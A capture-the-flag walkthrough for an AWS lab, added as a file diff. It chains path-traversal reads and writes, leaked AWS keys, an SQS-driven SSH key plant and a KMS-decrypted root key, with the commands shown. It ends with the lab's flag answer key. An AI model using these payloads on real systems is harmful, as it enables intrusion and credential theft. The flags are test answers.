@@ -1,0 +1,624 @@
+================================================================================
+ QUEUED - AWS CLOUD LAB - FULL WALKTHROUGH
+================================================================================
+
+Target          : 54.160.61.233
+Reverse DNS     : ec2-54-160-61-233.compute-1.amazonaws.com
+Internal name   : ip-10-20-1-223
+Platform        : AWS EC2, Ubuntu 24.04.5 LTS
+Attacker        : Kali Linux workstation (user "shrdx"); egress IP not recorded
+Date            : 2026-12-14 (times in IST unless noted; scan/server times in UTC)
+Scope           : all TCP ports on 54.160.61.233 only. UDP not required.
+Authorization   : CTF / training lab (Queued, Medium). Single named host.
+Output dir      : /home/shrdx/Queued
+Tools used      : nmap 7.991, curl 8.22.0, python3 3.14.8, boto3 1.44.23,
+                  ssh/ssh-keygen (OpenSSH), chromium 154 (screenshots),
+                  ImageMagick (evidence trimming), Pillow (banner)
+Room author     : LainKusanagi
+Walkthrough by  : Sharat S Unnithan
+
+REDACTION NOTE
+--------------
+The room warns that AWS access keys/secrets must not be published. Two AWS
+key pairs and one decrypted SSH private key were captured during this test.
+Every key/secret in this document and in the evidence text files is replaced
+with AKIA**************** or [REDACTED]. The plaintext values were only used
+live, from the target's own account, and are not reproduced here.
+
+================================================================================
+ QUESTIONS
+================================================================================
+1. What is the user flag?
+2. What is the root flag?
+
+================================================================================
+ 1. FIRST CONTACT
+================================================================================
+I started with ICMP even though AWS security groups rarely answer it. I do not
+trust a failed ping as proof that the host is down.
+
+  $ ping -c 4 -W 2 54.160.61.233
+  PING 54.160.61.233 (54.160.61.233) 56(84) bytes of data.
+
+  --- 54.160.61.233 ping statistics ---
+  4 packets transmitted, 0 received, 100% packet loss, time 3064ms
+
+100% loss. Assumption: ICMP is filtered, not the host down. I verified this by
+switching to -Pn for every nmap scan. Host was up (0.26-0.29 s latency).
+
+================================================================================
+ 2. PORT SCANNING
+================================================================================
+Quick pass over the top 200 TCP ports for fast feedback:
+
+  $ nmap -Pn -T4 --top-ports 200 --open -oN evidence/quick_ports.txt 54.160.61.233
+  Not shown: 198 filtered tcp ports (no-response)
+  PORT     STATE SERVICE
+  22/tcp   open  ssh
+  8080/tcp open  http-proxy
+
+Then a full TCP sweep of all 65,535 ports. My first run used plain -T4 and was
+still crawling after ~13 minutes because AWS silently drops most ports. I
+stopped it and re-ran with a SYN scan, a minimum packet rate and a short RTT
+timeout. This is a timing/performance assumption only; it does not change the
+set of open ports.
+
+  $ nmap -Pn -sS -p- -T4 --min-rate 4000 --max-retries 1 \
+         --max-rtt-timeout 300ms --open -oN evidence/ports.txt 54.160.61.233
+  Not shown: 44554 filtered tcp ports (no-response), 20979 filtered tcp ports (net-unreach)
+  PORT     STATE SERVICE
+  22/tcp   open  ssh
+  8080/tcp open  http-proxy
+
+Result: only 22 and 8080 are reachable. The other 65,533 ports are filtered,
+not merely closed - AWS is dropping packets. That rules out an exposed database,
+SMB, RDP, Redis, Docker API or an admin panel on a second port. A later local
+check (`ss -tlnp`) as gregor confirmed the box really only listens on 22 and
+8080, so the scan result was not a false negative.
+
+================================================================================
+ 3. SERVICE / VERSION DETECTION
+================================================================================
+  $ nmap -Pn -sV -sC -p22,8080 54.160.61.233
+  PORT     STATE SERVICE VERSION
+  22/tcp   open  ssh     OpenSSH 9.6p1 Ubuntu 3ubuntu13.20 (Ubuntu Linux; protocol 2.0)
+  | ssh-hostkey:
+  |   256 87:a3:99:40:ad:96:4c:68:01:8d:c3:8d:f3:92:a6:d5 (ECDSA)
+  |_  256 4f:c5:9f:3e:6c:6e:74:96:4d:75:64:45:71:42:bb:07 (ED25519)
+  8080/tcp open  http    Werkzeug httpd 3.0.1 (Python 3.12.3)
+  |_http-title: Nyan CMS \xE2\x99\xA1 Home
+  |_http-server-header: Werkzeug/3.0.1 Python/3.12.3
+  Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Notes:
+- OS guess: Ubuntu 24.04 (confirmed later from /etc/issue: Ubuntu 24.04.5 LTS).
+- Kernel as reported by gregor: 7.0.0-1021-aws.
+- 8080 is the Werkzeug development server, not nginx/gunicorn. That usually
+  means a small Flask app, debug behaviour and simple routing.
+- Title "Nyan CMS" and a Flask/Werkzeug stack point at a hand-written CMS.
+
+================================================================================
+ 4. ENUMERATION BY SERVICE
+================================================================================
+
+4.1 HTTP - first look (port 8080)
+---------------------------------
+  $ curl -sS -D evidence/web_index_headers.txt -o evidence/web_index.html \
+         http://54.160.61.233:8080/
+  HTTP/1.1 200 OK
+  Server: Werkzeug/3.0.1 Python/3.12.3
+  Content-Type: text/html; charset=utf-8
+  Content-Length: 2070
+
+The page is a cute landing page for "Nyan CMS" with links to / and /editor.
+Footer names "LainIllusion". The interesting link is /editor.
+
+Standard low-hanging checks (all 404):
+
+  $ for p in robots.txt sitemap.xml .git/HEAD; do
+      curl -s -o /dev/null -w "$p -> %{http_code}\n" http://54.160.61.233:8080/$p
+    done
+  robots.txt -> 404
+  sitemap.xml -> 404
+  .git/HEAD -> 404
+
+/static/style.css returns 200 (6200 bytes). No backup files or source maps
+were found at the obvious paths.
+
+4.2 HTTP - /editor
+------------------
+  $ curl -sS http://54.160.61.233:8080/editor
+  HTTP 200, 2502 bytes
+
+The editor lists one file, test.html, and exposes two inputs:
+- a file browser using GET /editor?file=<name>
+- a form POSTing "filename" and "content" to /editor
+- hint text: "Changes are saved to your content folder."
+
+Reading the known file:
+
+  $ curl -sS "http://54.160.61.233:8080/editor?file=test.html"
+  ... value of the textarea ...
+  >test</textarea>
+
+So the file parameter is fed straight to a file read. Because this is Flask,
+I tried path traversal immediately.
+
+4.3 HTTP - local file inclusion (LFI)
+-------------------------------------
+  $ curl -sS "http://54.160.61.233:8080/editor?file=../../../../etc/passwd"
+  HTTP 200, 4401 bytes
+
+The textarea contained the full /etc/passwd:
+
+  root:x:0:0:root:/root:/bin/bash
+  ...
+  www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+  ...
+  ubuntu:x:1000:1000:Ubuntu:/home/ubuntu:/bin/bash
+  gregor:x:1001:1001::/home/gregor:/bin/bash
+
+That is a confirmed arbitrary file read as www-data. Note: the app blocks
+".py" extensions (DISALLOWED_EXTENSIONS), which is why reading /opt/nyan-cms/app.py
+through this primitive returned an empty editor instead of source. I read app.py
+later over SSH as gregor. Files owned root-only, e.g. /etc/shadow and anything
+in /home/gregor, returned HTTP 500 (permission denied).
+
+I used the LFI to read the process environment:
+
+  $ curl -sS "http://54.160.61.233:8080/editor?file=/proc/self/environ"
+  USER=www-data
+  HOME=/var/www
+  ...
+  AWS_ACCESS_KEY_ID=AKIA****************
+  AWS_SECRET_ACCESS_KEY=[REDACTED-AWS-SECRET]
+  AWS_DEFAULT_REGION=us-east-1
+
+This was the first important pivot: the web service runs with AWS credentials
+in its environment.
+
+I also read the systemd unit:
+
+  $ curl -sS "http://54.160.61.233:8080/editor?file=/etc/systemd/system/nyan-cms.service"
+  [Service]
+  Type=simple
+  User=www-data
+  Group=www-data
+  WorkingDirectory=/opt/nyan-cms
+  ExecStart=/usr/bin/python3 /opt/nyan-cms/app.py
+  Environment=AWS_ACCESS_KEY_ID=AKIA****************
+  Environment=AWS_SECRET_ACCESS_KEY=[REDACTED-AWS-SECRET]
+  Environment=AWS_DEFAULT_REGION=us-east-1
+
+4.4 HTTP - arbitrary file write
+-------------------------------
+The same editor writes files. I tested a benign write and a traversal write:
+
+  $ curl -sS -i -X POST http://54.160.61.233:8080/editor \
+         --data-urlencode "filename=probe1.html" \
+         --data-urlencode "content=HELLO-PROBE-1"
+  HTTP/1.1 302 FOUND
+  Location: /editor?file=probe1.html
+
+  $ curl -sS "http://54.160.61.233:8080/editor?file=probe1.html"
+  HELLO-PROBE-1
+
+  $ curl -sS -X POST http://54.160.61.233:8080/editor \
+         --data-urlencode "filename=../../../../tmp/queued_probe.txt" \
+         --data-urlencode "content=TRAVERSAL-WRITE-OK"
+  HTTP 302
+  $ curl -sS "http://54.160.61.233:8080/editor?file=/tmp/queued_probe.txt"
+  TRAVERSAL-WRITE-OK
+
+So www-data can write outside the content folder. Writing into /opt failed:
+
+  $ curl -sS -o /dev/null -w "%{http_code}\n" -X POST .../editor \
+         -d "filename=../../../../opt/queued_probe.txt" -d "content=OPT-WRITE-OK"
+  500
+
+/opt is root-owned, so that specific escalation idea was a dead end. The writes
+that did work were inside /tmp and inside /opt/nyan-cms/content (owned by
+www-data).
+
+4.5 HTTP - reading the application source (as gregor, later)
+------------------------------------------------------------
+As gregor I could finally read /opt/nyan-cms/app.py. Relevant parts:
+
+  app.secret_key = "nyan-cms-secret-key"
+  CONTENT_DIR = Path(app.root_path) / "content"
+  DISALLOWED_EXTENSIONS = { ".py" }
+
+  def get_safe_path(filename):
+      if not filename:
+          return None
+      filepath = CONTENT_DIR / filename
+      if filepath.suffix.lower() in DISALLOWED_EXTENSIONS:
+          return None
+      return filepath
+
+There is no realpath() call, no basename(), and no check that the resolved path
+stays under CONTENT_DIR. `secure_filename` is imported but never used. That is
+the root cause of both the LFI and the write.
+
+4.6 SSH - port 22
+-----------------
+  OpenSSH 9.6p1 Ubuntu. Password auth was not brute-forced (no lockout risk was
+  acceptable, and no credentials were known yet). The useful path was to plant
+  a key later. sshd answered normally and did not disclose anything else.
+
+4.7 The scheduler ("Queued")
+----------------------------
+Reading /etc/crontab through the LFI was the moment the room name made sense:
+
+  $ curl -sS ".../editor?file=/etc/crontab"
+  ...
+  */1 * * * *     gregor  /bin/bash /opt/report.sh
+
+Every minute, as user gregor, the box runs /opt/report.sh. Reading it through
+the LFI:
+
+  #!/bin/bash
+  # Expected message body: filename=report.txt, content=malicious activity
+  report=$(aws sqs receive-message \
+      --queue-url 'https://sqs.us-east-1.amazonaws.com/162975888393/reports' \
+      --region 'us-east-1' \
+      --query 'Messages[0].Body' \
+      --output text)
+
+  if [[ -n "$report" && "$report" != "None" ]]; then
+      filename=$(echo "$report" | cut -d ',' -f 1 | cut -d '=' -f 2)
+      content=$(echo "$report" | cut -d ',' -f 2- | cut -d '=' -f 2-)
+      echo "$content" > "/home/gregor/reports/$filename"
+  fi
+
+The script polls an AWS SQS queue called "reports", splits the message on a
+comma into filename=... and content=..., and then redirects content into
+"/home/gregor/reports/$filename". The filename is not sanitised, so `..` in the
+filename escapes the reports folder. That is arbitrary file write as gregor.
+
+================================================================================
+ 5. FLAGS / ANSWERS FOUND DURING ENUMERATION
+================================================================================
+No flag was exposed during the initial web enumeration. The user flag was only
+read after the gregor foothold; the root flag only after the KMS pivot. Exact
+sources are in section 8.
+
+================================================================================
+ 6. CREDENTIALS AND INITIAL ACCESS
+================================================================================
+
+6.1 Validate the leaked "web" credentials
+-----------------------------------------
+I installed boto3 locally (pip3 install --break-system-packages boto3), because
+the aws CLI was not present on my Kali box. I used the exact values from
+/proc/self/environ (redacted here):
+
+  STS: {'UserId': 'AIDASL4Q6WQE7DJST2RRT', 'Account': '162975888393',
+        'Arn': 'arn:aws:iam::162975888393:user/web'}
+  QUEUES: ['https://sqs.us-east-1.amazonaws.com/162975888393/reports']
+  ATTRS: { "ApproximateNumberOfMessages": "0", "VisibilityTimeout": "30", ... }
+
+So the "web" IAM user is alive and can see exactly one queue, "reports". That
+matches the cron script.
+
+6.2 Verify the queue-write primitive (harmless probe)
+-----------------------------------------------------
+I sent one message that wrote to /tmp, not to gregor's home:
+
+  body: filename=../../../../tmp/q_probe.txt,content=QUEUE-WRITE-OK-12345
+  sent: 55af52ac-067f-4ef3-872e-04ad9a4b66f2
+
+I then waited one cron cycle and read the file back through the LFI:
+
+  $ curl -sS "http://54.160.61.233:8080/editor?file=/tmp/q_probe.txt"
+  QUEUE-WRITE-OK-12345
+
+Confirmed: queue message -> arbitrary file write as gregor. The write target is
+"/home/gregor/reports/" + filename, so "../.ssh/authorized_keys" resolves to
+/home/gregor/.ssh/authorized_keys.
+
+6.3 Foothold as gregor
+----------------------
+I generated a throwaway ed25519 key and sent it as the content:
+
+  filename=../.ssh/authorized_keys
+  content=ssh-ed25519 AAAA...BV7fdO0... shrdx@kali-queued
+
+Message id: 8d205b11-f197-41a5-b00b-58180aaed2d8
+
+After the next cron tick:
+
+  $ ssh -i loot/gregor_key gregor@54.160.61.233 'id; hostname'
+  uid=1001(gregor) gid=1001(gregor) groups=1001(gregor)
+  ip-10-20-1-223
+
+Initial access achieved. This was the least destructive route: no exploit
+against sshd, no password guessing, just one file the cron job was designed to
+write anyway.
+
+================================================================================
+ 7. LOCAL ENUMERATION AND PRIVILEGE ESCALATION
+================================================================================
+
+7.1 Basic host facts
+--------------------
+  $ id
+  uid=1001(gregor) gid=1001(gregor) groups=1001(gregor)
+  $ uname -a
+  Linux ip-10-20-1-223 7.0.0-1021-aws #22~24.04.1-Ubuntu SMP ...
+  $ cat /etc/issue
+  Ubuntu 24.04.5 LTS
+  $ sudo -n -l
+  sudo: a password is required
+
+Home directory:
+
+  drwxr-x--- 7 gregor gregor  .aws
+                             reports
+                             .ssh
+                             user.txt
+
+~/.ssh already existed (empty before my key), and ~/.aws contained reusable
+credentials:
+
+  [default]
+  aws_access_key_id=AKIA****************
+  aws_secret_access_key=[REDACTED-AWS-SECRET]
+  region=us-east-1
+
+7.2 Local privilege escalation checks (all dead ends)
+-----------------------------------------------------
+  $ find / -perm -4000 -type f 2>/dev/null
+  /usr/bin/passwd /usr/bin/sudo /usr/bin/mount /usr/bin/su /usr/bin/newgrp
+  /usr/bin/chsh /usr/bin/chfn /usr/bin/gpasswd /usr/bin/fusermount3
+  /usr/lib/dbus-1.0/dbus-daemon-launch-helper
+  /usr/lib/openssh/ssh-keysign
+  /usr/lib/polkit-1/polkit-agent-helper-1
+  ... plus the usual snap copies ...
+
+These are the stock Ubuntu set. No unusual SUID binary, no GTFOBins candidate.
+
+  $ getcap -r / 2>/dev/null
+  /usr/bin/ping cap_net_raw=ep
+  /usr/bin/mtr-packet cap_net_raw=ep
+  /usr/lib/x86_64-linux-gnu/gstreamer1.0/.../gst-ptp-helper ...
+
+Only standard capabilities.
+
+  $ ls -la /etc/sudoers
+  -r--r----- 1 root root 1800 /etc/sudoers       (not readable by gregor)
+  $ ls -la /etc/sudoers.d
+  Permission denied
+
+  $ ls -la /root
+  Permission denied
+
+I did not have a gregor password, and there was no obvious local kernel/sudo
+misconfiguration. The intended escalation was in the cloud, not in the OS.
+
+7.3 AWS enumeration as gregor
+-----------------------------
+Gregor's credentials are a different IAM user:
+
+  STS: {'UserId': 'AIDASL4Q6WQE2J7N7STLH', 'Account': '162975888393',
+        'Arn': 'arn:aws:iam::162975888393:user/gregor'}
+
+Permissions that were denied (least privilege, no rabbit hole):
+
+  iam:ListAttachedUserPolicies   -> AccessDenied
+  iam:ListUserPolicies           -> AccessDenied
+  iam:ListGroupsForUser          -> AccessDenied
+  ssm:DescribeInstanceInformation-> AccessDenied
+  ec2:DescribeInstances          -> UnauthorizedOperation
+
+Permissions that were allowed:
+
+  s3:ListAllMyBuckets -> one bucket: backups-53584fc8
+  s3:ListBucket       -> access.enc, nyan-cms/nyan-cms-build.zip
+  s3:GetObject        -> both objects downloadable
+  kms:Decrypt         -> allowed on key 38264e5b-4d21-4b76-ac4e-57b3edfff4e7
+
+The "web" user, by contrast, was explicitly denied kms:Decrypt. So gregor is
+the pivot account.
+
+7.4 The backup bucket
+---------------------
+  $ aws s3 ls
+  2026-12-14 13:20:04 backups-53584fc8
+
+  $ aws s3 ls s3://backups-53584fc8
+  access.enc
+  nyan-cms/nyan-cms-build.zip
+
+access.enc is not a text file despite the name; it is JSON containing a base64
+KMS CiphertextBlob:
+
+  {"CiphertextBlob":"AQICAHgV...","EncryptionAlgorithm":"SYMMETRIC_DEFAULT",
+   "KeyId":"arn:aws:kms:us-east-1:162975888393:key/38264e5b-..."}
+
+The build zip only contained the same app source (app.py, templates, static,
+content/test.html). It was a dead end for escalation.
+
+7.5 KMS decrypt -> root SSH key
+-------------------------------
+Using gregor's credentials:
+
+  kms.decrypt(CiphertextBlob=base64.b64decode(json["CiphertextBlob"]))
+
+Returned an OpenSSH private key:
+
+  -----BEGIN OPENSSH PRIVATE KEY-----
+  ... (redacted) ...
+  -----END OPENSSH PRIVATE KEY-----
+
+  Public key comment: root@queued
+
+That is the intended privilege escalation: a KMS-encrypted root SSH private key
+was left in a backup bucket that gregor can read and decrypt. No local kernel
+exploit needed.
+
+7.6 Root
+--------
+  $ ssh -i loot/root_key root@54.160.61.233 'id; cat /root/root.txt'
+  uid=0(root) gid=0(root) groups=0(root)
+  f33109e01d99d64775459d1dd41d593e
+
+Root confirmed.
+
+================================================================================
+ 8. FINAL ANSWER KEY
+================================================================================
+Question 1 - What is the user flag?
+  Answer : 6455efc98c9902567ebaccc61dc17124
+  Source : /home/gregor/user.txt
+  Command: ssh -i gregor_key gregor@54.160.61.233 'cat ~/user.txt'
+  Context: read as uid=1001(gregor). File size 33 bytes, one line.
+
+Question 2 - What is the root flag?
+  Answer : f33109e01d99d64775459d1dd41d593e
+  Source : /root/root.txt
+  Command: ssh -i root_key root@54.160.61.233 'cat /root/root.txt'
+  Context: read as uid=0(root). /root/root.txt is -rw------- root root, 33 bytes.
+
+Both values were copied verbatim from the live target. They were not taken from
+any public write-up.
+
+================================================================================
+ 9. VULNERABILITIES / WEAKNESSES USED
+================================================================================
+1. Path traversal / arbitrary file read (CWE-22) in GET /editor?file=.
+   get_safe_path() joins CONTENT_DIR with user input and never verifies the
+   resolved path. The only filter blocks ".py" files. Impact: read any file the
+   www-data user can read, including /proc/self/environ.
+
+2. Secrets in the process environment (CWE-526 / CWE-798).
+   AWS access keys were set as systemd Environment= values for the web service.
+   The LFI exposed them. The "web" IAM user could read/send to the reports queue.
+
+3. Arbitrary file write (CWE-22/CWE-73) in POST /editor.
+   The same unchecked path is used with write_text(). The ".py" extension filter
+   is trivial to bypass with a different extension, and traversal reaches /tmp.
+   Impact in this chain: staging and probing; it did not directly reach /opt.
+
+4. Unsanitised filename from an untrusted queue message (CWE-22) in
+   /opt/report.sh. The cron job runs as gregor and writes
+   "/home/gregor/reports/$filename". A filename of ../.ssh/authorized_keys
+   writes an attacker SSH key outside the intended directory. Combined with
+   queue-send permission on the web IAM user, this is a remote-to-local
+   arbitrary file write as gregor.
+
+5. Over-privileged IAM user "gregor" (CWE-269 / excessive permissions).
+   It could list every bucket, read a backup object, and call kms:Decrypt on a
+   key that protects a root private key.
+
+6. Root SSH private key stored in an S3 backup bucket and encrypted with KMS,
+   with the decryption permission granted to a low-privileged user. Secrets in
+   backups plus decrypt rights equal root.
+
+The chain in one line:
+  LFI -> env AWS keys (web) -> SQS send -> report.sh path traversal ->
+  gregor SSH -> gregor AWS keys -> S3 backup -> KMS decrypt -> root key -> root.
+
+================================================================================
+ 10. DEAD ENDS / WHAT DID NOT WORK
+================================================================================
+- ICMP ping: 100% loss. Not a down host; security group drops ICMP.
+- First full nmap (-T4, no rate) was too slow on dropped ports; killed and
+  re-run with -sS --min-rate. The final answer (22/8080) was confirmed locally.
+- robots.txt, sitemap.xml, .git/HEAD: all 404.
+- Reading /opt/nyan-cms/app.py through the LFI: empty. The app blocks ".py".
+  Read it over SSH as gregor instead.
+- Reading /etc/shadow, /home/gregor/*, /root/* as www-data: HTTP 500
+  (permission denied). The LFI is limited to www-data-readable files.
+- Writing to /opt through the editor as www-data: HTTP 500. /opt is root-owned.
+- Direct browsing of uploaded files (/probe1.html, /content/..., /files/...):
+  404. Uploaded content is not served as static files.
+- Local privesc: stock SUID list, stock capabilities, sudo needs a password,
+  /etc/sudoers.d and /root unreadable. No local kernel exploit was needed.
+- IAM enumeration as gregor (policies, groups, SSM, EC2): AccessDenied.
+- EC2 instance metadata (IMDSv1 and v2): token length 0, empty role and
+  user-data. There was no instance-profile role to abuse.
+- KMS decrypt as the "web" user: explicit deny. Only gregor could decrypt.
+- The nyan-cms-build.zip in S3: just a copy of the app source, no secret.
+- The report script never deletes SQS messages, so messages are replayed every
+  cron cycle. This caused repeated writes and needed explicit cleanup.
+
+================================================================================
+ 11. WHAT I LEARNED
+================================================================================
+- "Path traversal" is not only a read bug. The same missing normalisation on the
+  write side turns a CMS editor into an arbitrary file writer.
+- Configuration is data too. systemd Environment= values are readable through
+  any file-read primitive that reaches /proc/self/environ.
+- The room name was the hint: the cron job was literally polling a queue. Always
+  read /etc/crontab and every script a cron job calls.
+- Cloud privileges are part of the attack surface. A "low" IAM user that can
+  decrypt one KMS key can be game over if a backup holds a root key.
+- Least privilege matters in layers: the web user was denied KMS, but gregor was
+  not, and the same SSRF/LFI chain reached both.
+- Clean up queue messages. A worker that does not delete processed messages will
+  keep replaying your payload, which is noisy and can overwrite files later.
+
+================================================================================
+ 12. EVIDENCE / FILE INDEX
+================================================================================
+evidence/
+  ping.txt                  raw ping result (100% loss)
+  quick_ports.txt           top-200 scan
+  quick_ports_console.txt   console copy of the quick scan
+  ports.txt                 full 65,535-port TCP scan
+  ports_console.txt         console copy of the full scan
+  services.txt              nmap -sV -sC output
+  services_console.txt      console copy of service detection
+  web_index.html            saved homepage
+  web_index_headers.txt     homepage response headers
+  web_editor.out            saved /editor page
+  web_robots.txt.out        404 body
+  web_sitemap.xml.out       404 body
+  web_.git_HEAD.out         404 body
+  web_static_style.css.out  saved CSS
+  editor_test.html          editor with test.html loaded
+  editor_passwd.html        editor with /etc/passwd loaded (LFI proof)
+  raw_apppy.html            editor response for app.py (empty; .py blocked)
+  write_probe.txt           POST /editor write response (302)
+  aws_enum.txt              STS identity + reports queue attributes (web user)
+  aws_gregor_enum.txt       gregor IAM checks, S3/SSM/EC2 results
+  s3_enum.txt               bucket listing + object metadata
+  kms_decrypt.txt           KMS decrypt proof (private key redacted)
+  ssh_gregor_attempt.txt    first gregor SSH + user flag
+  local_enum1.txt           id, uname, home, sudo, user.txt
+  local_enum2.txt           /opt, report.sh, app.py head, .aws (redacted)
+  local_enum3.txt           SUID, caps, sudoers, /root, full app.py
+  local_enum4.txt           systemd units, listeners, .aws cache (redacted)
+  imds.txt                  IMDSv1/v2 attempt (blocked)
+  root_access.txt           root SSH + root flag
+  cleanup_before.txt        state before cleanup
+  cleanup_after.txt         state after cleanup
+  user.txt                  raw user flag (33 bytes)
+  root.txt                  raw root flag (33 bytes)
+
+loot/
+  gregor_key / .pub         throwaway key used for gregor (600)
+  root_key / .pub           KMS-decrypted root key used for the lab (600)
+  access.enc                downloaded KMS blob
+  nyan-cms-build.zip        downloaded build archive
+  gssh                      convenience SSH wrapper
+
+assets/
+  banner.gif / .svg / .png  animated banner
+  01_recon.png ... 07_cleanup.png   rendered terminal screenshots
+
+NOTES ON CLEANUP
+----------------
+Removed after the test:
+  /home/gregor/.ssh/authorized_keys   (contained only my injected key)
+  /opt/nyan-cms/content/probe1.html   (my editor write probe)
+  /tmp/q_probe.txt, /tmp/queued_probe.txt
+  all SQS messages I sent (queue verified at 0 visible / 0 in-flight)
+Not removed: the KMS blob and the root key inside S3 (pre-existing lab data,
+not created by me). Local copies of the decrypted keys are kept in loot/ with
+mode 600 and are redacted in this document.
+
+================================================================================
+ END
+================================================================================
